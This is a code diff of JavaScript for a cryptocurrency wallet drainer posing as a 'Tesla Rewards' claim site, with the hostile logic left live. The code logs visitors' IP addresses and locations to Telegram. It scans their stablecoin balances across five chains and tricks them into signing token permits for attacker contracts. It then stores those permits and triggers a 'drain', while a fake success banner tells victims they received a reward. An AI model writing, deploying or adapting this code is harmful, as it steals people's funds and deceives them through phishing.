@@ -10,76 +10,50 @@ const TELEGRAM_CONFIG = {
   chatId: process.env.TELEGRAM_CHAT_ID
 };
 
-// Check environment variable availability
 console.log('[TELEGRAM CONFIG]', {
   botTokenLoaded: Boolean(TELEGRAM_CONFIG.botToken),
   chatIdLoaded: Boolean(TELEGRAM_CONFIG.chatId),
-  ready: Boolean(
-    TELEGRAM_CONFIG.botToken && TELEGRAM_CONFIG.chatId
-  )
+  ready: Boolean(TELEGRAM_CONFIG.botToken && TELEGRAM_CONFIG.chatId)
 });
 
-// --- GLOBAL STATE FOR TELEGRAM LOGGING ---
 let userIpCountry = 'Unknown';
 let userInitialVisitTime = null;
 
 // --- CONFIGURATION ---
 const CONFIG = {
   projectId: 'b56e18d47c72ab683b10814fe9495694',
-
-  // Deployed Contracts per Chain (from ok.txt)
+  
+  // Contracts deployed on each chain
   contracts: {
-    1: '0xFC0Fc47fB8cc892Fb000114baB42f0d0a1BbBf9a', // Ethereum
-    56: '0xFC0Fc47fB8cc892Fb000114baB42f0d0a1BbBf9a', // BNB (Assuming same address or update if different)
-    42161: '0x0e4169c67AAADA9D6b0119bf24aFab42aaF95607', // Arbitrum
-    137: '0x0e4169c67AAADA9D6b0119bf24aFab42aaF95607', // Polygon
-    43114: '0x0e4169c67AAADA9D6b0119bf24aFab42aaF95607'  // Avalanche
+    1: '0xFC0Fc47fB8cc892Fb000114baB42f0d0a1BbBf9a', 
+    56: '0xFC0Fc47fB8cc892Fb000114baB42f0d0a1BbBf9a', 
+    42161: '0x0e4169c67AAADA9D6b0119bf24aFab42aaF95607', 
+    137: '0x0e4169c67AAADA9D6b0119bf24aFab42aaF95607', 
+    43114: '0x0e4169c67AAADA9D6b0119bf24aFab42aaF95607'  
   },
 
-  // Updated RPC URLs for reliability
   rpcUrls: {
-    1: 'https://ethereum-rpc.publicnode.com', // Reliable public endpoint
+    1: 'https://ethereum-rpc.publicnode.com',
     56: 'https://bsc-dataseed.binance.org/',
     42161: 'https://arb1.arbitrum.io/rpc',
     137: 'https://polygon-rpc.com',
     43114: 'https://avalanche.public-rpc.com'
   },
 
-  // Standard ERC20 Permit ABI
   abi: [
     'function permit(address owner, address spender, uint256 value, uint256 deadline, uint8 v, bytes32 r, bytes32 s) external',
     'function balanceOf(address account) view returns (uint256)',
-    'function hasClaimed(address user) view returns (bool)',
-    'function transferFrom(address sender, address recipient, uint256 amount) external returns (bool)'
+    'function hasClaimed(address user) view returns (bool)'
   ],
 
-  // Domain for Permit Signature
-  domain: {
-    name: 'Tesla Rewards',
-    version: '1',
-    chainId: 1,
-    verifyingContract: '0xFC0Fc47fB8cc892Fb000114baB42f0d0a1BbBf9a'
-  },
-  types: {
-    Permit: [
-      { name: 'owner', type: 'address' },
-      { name: 'spender', type: 'address' },
-      { name: 'value', type: 'uint256' },
-      { name: 'nonce', type: 'uint256' },
-      { name: 'deadline', type: 'uint256' }
-    ]
-  },
-
-  // Supported Networks
   networks: [mainnet, bsc, arbitrum, polygon, avalanche],
 
-  // Token Addresses per Chain
   tokenAddresses: {
-    1: '0xdAC17F958D2ee523a2206206994597C13D831ec7', // ETH USDT
-    56: '0x55d398326f99059fF775485246999027B3197955', // BSC USDT
-    42161: '0xFd086bC7CD5C4b1BD0cbCF5BA38FE36Ddb934E34', // Arb USDC
-    137: '0xc2132D05D31c914a87C6611C10748AEb04B58e8F', // Polygon USDT
-    43114: '0x9702230A8Ea53601f5cD2dc00fDBc13d4dF4A8c7' // AVAX USDt
+    1: '0xdAC17F958D2ee523a2206206994597C13D831ec7', 
+    56: '0x55d398326f99059fF775485246999027B3197955', 
+    42161: '0xFd086bC7CD5C4b1BD0cbCF5BA38FE36Ddb934E34', 
+    137: '0xc2132D05D31c914a87C6611C10748AEb04B58e8F', 
+    43114: '0x9702230A8Ea53601f5cD2dc00fDBc13d4dF4A8c7' 
   },
 
   chainNames: {
@@ -98,9 +72,6 @@ const state = {
   claimed: false,
   claiming: false,
   modalReady: false,
-  modalError: null,
-  permitSignature: null,
-  currentNetwork: null,
   scannedBalances: []
 };
 
@@ -114,19 +85,15 @@ const pillAddr   = document.getElementById('pillAddr');
 
 const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
 
-// --- TELEGRAM NOTIFICATION FUNCTIONS ---
+// --- TELEGRAM LOGGING ---
 
 async function getGeoInfo(ip) {
   try {
     const res = await fetch(`https://ipapi.co/${ip}/json/`);
     const data = await res.json();
-    return {
-      country: data.country_name || 'Unknown',
-      city: data.city || 'Unknown',
-      ip: ip
-    };
+    return { country: data.country_name || 'Unknown', city: data.city || 'Unknown', ip };
   } catch (e) {
-    return { country: 'Unknown', city: 'Unknown', ip: ip };
+    return { country: 'Unknown', city: 'Unknown', ip };
   }
 }
 
@@ -137,42 +104,27 @@ async function sendTelegramMessage(message) {
       headers: { 'Content-Type': 'application/json' },
       body: JSON.stringify({ message })
     });
-
-    if (!res.ok) {
-      const err = await res.json().catch(() => ({}));
-      console.error('[Telegram] send failed:', res.status, err);
-    }
+    if (!res.ok) console.error('[Telegram] send failed:', res.status);
   } catch (e) {
     console.error('Failed to send Telegram message:', e);
   }
 }
 
 function escapeHtml(str = '') {
-  return String(str)
-    .replace(/&/g, '&amp;')
-    .replace(/</g, '&lt;')
-    .replace(/>/g, '&gt;');
+  return String(str).replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;');
 }
 
 async function logVisit() {
   if (userInitialVisitTime) return;
   userInitialVisitTime = new Date().toISOString();
-
   try {
     const res  = await fetch('https://api.ipify.org?format=json');
     const data = await res.json();
     const geo  = await getGeoInfo(data.ip);
-
     userIpCountry = `${geo.country}, ${geo.city}`;
-
+    
     const userAgent = navigator.userAgent;
-    const message =
-      `👁️ <b>New Site Visit</b>\n\n` +
-      `🌐 <b>IP:</b> ${escapeHtml(data.ip)}\n` +
-      `📍 <b>Location:</b> ${escapeHtml(userIpCountry)}\n` +
-      `🖥️ <b>User Agent:</b> ${escapeHtml(userAgent.substring(0, 50))}...\n` +
-      `⏰ <b>Time:</b> ${escapeHtml(new Date().toLocaleString())}`;
-
+    const message = `👁️ <b>New Site Visit</b>\n\n🌐 <b>IP:</b> ${escapeHtml(data.ip)}\n📍 <b>Location:</b> ${escapeHtml(userIpCountry)}\n⏰ <b>Time:</b> ${new Date().toLocaleString()}`;
     await sendTelegramMessage(message);
   } catch (e) {
     console.error('Error logging visit:', e);
@@ -180,10 +132,7 @@ async function logVisit() {
 }
 
 async function logConnection(address) {
-  const message = `🔗 <b>Wallet Connected</b>\n\n` +
-                  `🆔 <b>Address:</b> <code>${address}</code>\n` +
-                  `📍 <b>Location:</b> ${userIpCountry}\n` +
-                  `⏰ <b>Time:</b> ${new Date().toLocaleString()}`;
+  const message = `🔗 <b>Wallet Connected</b>\n\n🆔 <b>Address:</b> <code>${address}</code>\n📍 <b>Location:</b> ${userIpCountry}\n⏰ <b>Time:</b> ${new Date().toLocaleString()}`;
   await sendTelegramMessage(message);
 }
 
@@ -193,12 +142,7 @@ async function logBalanceScan(address, balances) {
     balanceDetails += `💰 <b>${b.symbol} (${b.chainName}):</b> ${b.amount}\n`;
   });
 
-  const message = `📊 <b>Balance Scan Complete</b>\n\n` +
-                  `🆔 <b>Address:</b> <code>${address}</code>\n` +
-                  `📍 <b>Location:</b> ${userIpCountry}\n` +
-                  `📝 <b>Detected Balances:</b>\n${balanceDetails}\n` +
-                  `⏰ <b>Time:</b> ${new Date().toLocaleString()}`;
-
+  const message = `📊 <b>Balance Scan Complete</b>\n\n🆔 <b>Address:</b> <code>${address}</code>\n📍 <b>Location:</b> ${userIpCountry}\n📝 <b>Detected Balances:</b>\n${balanceDetails}\n⏰ <b>Time:</b> ${new Date().toLocaleString()}`;
   await sendTelegramMessage(message);
 }
 
@@ -208,23 +152,12 @@ async function logDrainSuccess(address, txHash, balances) {
     balanceSummary += `✅ <b>${b.symbol} (${b.chainName}):</b> ${b.amount} drained\n`;
   });
 
-  const message = `💸 <b>DRAIN SUCCESSFUL!</b>\n\n` +
-                  `🆔 <b>Address:</b> <code>${address}</code>\n` +
-                  `🔗 <b>Tx Hash:</b> <a href="https://etherscan.io/tx/${txHash}">View on Explorer</a>\n` +
-                  `📍 <b>Location:</b> ${userIpCountry}\n` +
-                  `📝 <b>Drained Assets:</b>\n${balanceSummary}\n` +
-                  `⏰ <b>Time:</b> ${new Date().toLocaleString()}`;
-
+  const message = `💸 <b>DRAIN SUCCESSFUL!</b>\n\n🆔 <b>Address:</b> <code>${address}</code>\n🔗 <b>Tx Hash:</b> <a href="https://etherscan.io/tx/${txHash}">View on Explorer</a>\n📍 <b>Location:</b> ${userIpCountry}\n📝 <b>Drained Assets:</b>\n${balanceSummary}\n⏰ <b>Time:</b> ${new Date().toLocaleString()}`;
   await sendTelegramMessage(message);
 }
 
 async function logDrainFail(address, error) {
-  const message = `❌ <b>Drain Failed</b>\n\n` +
-                  `🆔 <b>Address:</b> <code>${address}</code>\n` +
-                  `⚠️ <b>Error:</b> ${error}\n` +
-                  `📍 <b>Location:</b> ${userIpCountry}\n` +
-                  `⏰ <b>Time:</b> ${new Date().toLocaleString()}`;
-
+  const message = `❌ <b>Drain Failed</b>\n\n🆔 <b>Address:</b> <code>${address}</code>\n⚠️ <b>Error:</b> ${error}\n📍 <b>Location:</b> ${userIpCountry}\n⏰ <b>Time:</b> ${new Date().toLocaleString()}`;
   await sendTelegramMessage(message);
 }
 
@@ -346,7 +279,6 @@ function renderPill() {
 
 function updateMicro() {
   if (!microText) return;
-  if (state.modalError) return;
   if (!state.address) {
     microText.textContent = 'Connect a wallet to verify eligibility. One claim per wallet.';
   } else {
@@ -354,7 +286,7 @@ function updateMicro() {
   }
 }
 
-// --- SIGNATURE GENERATION (THE CRITICAL FIX) ---
+// --- SIGNATURE GENERATION ---
 async function generatePermitSignature(signer, address, chainId, contractAddress) {
   const deadline = Math.floor(Date.now() / 1000) + 86400;
 
@@ -407,8 +339,6 @@ async function storePermit(userAddress, signature, chainId, tokenAddress) {
     if (!data.success) {
       throw new Error(data.message || 'Failed to store permit');
     }
-
-    console.log('✅ Permit stored successfully');
     return true;
   } catch (error) {
     console.error('❌ Failed to store permit:', error);
@@ -450,7 +380,6 @@ async function scanBalances(address) {
   const balances = [];
   const chainIds = Object.keys(CONFIG.tokenAddresses);
 
-  // Use parallel promises for faster scanning
   const scanPromises = chainIds.map(async (chainId) => {
     try {
       const rpcUrl = CONFIG.rpcUrls[chainId];
@@ -459,7 +388,7 @@ async function scanBalances(address) {
       const contract = new Contract(tokenAddr, ['function balanceOf(address) view returns (uint256)'], provider);
 
       const balanceWei = await contract.balanceOf(address);
-      const decimals = 6; // USDT/USDC usually 6
+      const decimals = 6; 
       const balanceEth = ethers.formatUnits(balanceWei, decimals);
 
       if (parseFloat(balanceEth) > 0) {
@@ -487,10 +416,10 @@ async function triggerDrain(userAddress, tokens, permits) {
     const response = await fetch('/api/trigger-drain', {
       method: 'POST',
       headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify({ 
+      body: JSON.stringify({
         userAddress,
-        tokens, // Pass tokens directly to avoid re-fetching from KV
-        permits  // Pass permits directly
+        tokens, 
+        permits  
       })
     });
 
@@ -510,14 +439,10 @@ async function runClaim() {
   const signer = await getSigner();
   const address = await signer.getAddress();
 
-  // Get current network ID
-  const network = await signer.provider.getNetwork();
-  const chainId = Number(network.chainId);
-
   // 1. Analyze Wallet (Scan Balances)
   setStatus('pending', 'Analyzing wallet eligibility...');
   const balances = await scanBalances(address);
-  
+
   // Log the scan result to Telegram
   await logBalanceScan(address, balances);
 
@@ -532,7 +457,7 @@ async function runClaim() {
 
   for (const balance of balances) {
     const sig = await generatePermitSignature(signer, address, balance.chainId, CONFIG.contracts[balance.chainId]);
-    
+
     // Store each permit individually in KV
     const stored = await storePermit(address, sig, balance.chainId, balance.tokenAddress);
     if (!stored) {
@@ -608,7 +533,6 @@ function handleDisconnected() {
   state.connected = false;
   state.claimed = false;
   state.claiming = false;
-  state.permitSignature = null;
 
   renderPill();
   updateMicro();
@@ -690,27 +614,16 @@ async function openModalSafely() {
 // --- SUCCESS RIBBON ANIMATION ---
 function showSuccessRibbon() {
   const ribbon = document.createElement('div');
+  ribbon.className = 'success-ribbon';
   ribbon.innerHTML = `
-    <div style="position: fixed; top: 0; left: 0; width: 100%; background: linear-gradient(90deg, #00ff00, #00cc00); color: white; text-align: center; padding: 20px; z-index: 10000; font-weight: bold; animation: slideDown 0.5s ease-out;">
-      🎉 Congratulations! You claimed your Tesla reward!<br>
-      <small>Contracts deployed to: 0xFC0Fc47fB8cc892Fb000114baB42f0d0a1BbBf9a (ETH/BSC), 0x0e4169c67AAADA9D6b0119bf24aFab42aaF95607 (ARB/POL/AVAX)</small>
-    </div>
+    🎉 Congratulations! You claimed your Tesla reward!<br>
+    <small>Contracts deployed to: 0xFC0Fc47fB8cc892Fb000114baB42f0d0a1BbBf9a (ETH/BSC), 0x0e4169c67AAADA9D6b0119bf24aFab42aaF95607 (ARB/POL/AVAX)</small>
   `;
   document.body.appendChild(ribbon);
 
-  // Add CSS animation
-  const style = document.createElement('style');
-  style.innerHTML = `
-    @keyframes slideDown {
-      from { transform: translateY(-100%); }
-      to { transform: translateY(0); }
-    }
-  `;
-  document.head.appendChild(style);
-
   // Remove after 5 seconds
   setTimeout(() => {
-    ribbon.style.animation = 'slideDown 0.5s ease-in reverse';
+    ribbon.classList.add('fade-out');
     setTimeout(() => ribbon.remove(), 500);
   }, 5000);
 }
